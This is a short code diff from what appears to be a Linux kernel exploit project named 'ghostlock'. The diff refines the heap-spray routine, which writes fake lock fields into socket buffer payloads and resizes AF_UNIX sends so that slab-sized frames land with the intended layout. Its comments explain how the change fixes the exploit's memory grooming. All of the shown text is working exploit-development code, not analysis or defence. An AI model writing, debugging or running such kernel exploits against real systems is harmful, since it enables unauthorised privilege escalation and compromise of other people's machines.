@@ -715,7 +715,7 @@ namespace ghostlock::support {
         const bool wake_state_layout =
                 compact && session::g_exploit_session.profile.compact_waiter_has_wake_state();
 
-        for (size_t chunk = 0; chunk < send_size; chunk += slab_size) {
+        for (size_t chunk = 0; chunk + slab_size <= send_size; chunk += slab_size) {
             unsigned char *p = skb_buf() + chunk + chunk_bias;
 
             put32(p, kernel::LOCK_OFF + 0x00, 0);
@@ -1007,7 +1007,15 @@ namespace ghostlock::support {
                      tcp_layout ? "tcp" : "page", required_order);
             return 0;
         }
-        const size_t send_size = slab_size * 2;
+        /* One skb, one frag per message: send exactly the linear header plus
+         * the slab-sized frag. A 2*slab_size send is split by AF_UNIX into a
+         * first skb (linear 0xE80 + frag) and a second skb whose frag is the
+         * page shifted by 0x180, so a delivery on that trailing frag carries
+         * the wrong layout ([9] reads owner 0). Every message is therefore
+         * one frag with the correct chunk-0 payload, and one send = one
+         * order-3 block for the drain's accounting. */
+        const size_t send_size =
+                static_cast<size_t>(-kernel::SKB_DATA_DELTA) + slab_size;
         const size_t objects_per_slab = slab_size / spray_stride;
         mm_objs_per_slab = objects_per_slab != 0 ? objects_per_slab : 1;
         session::g_exploit_session.heap.mm_slab_size = slab_size;
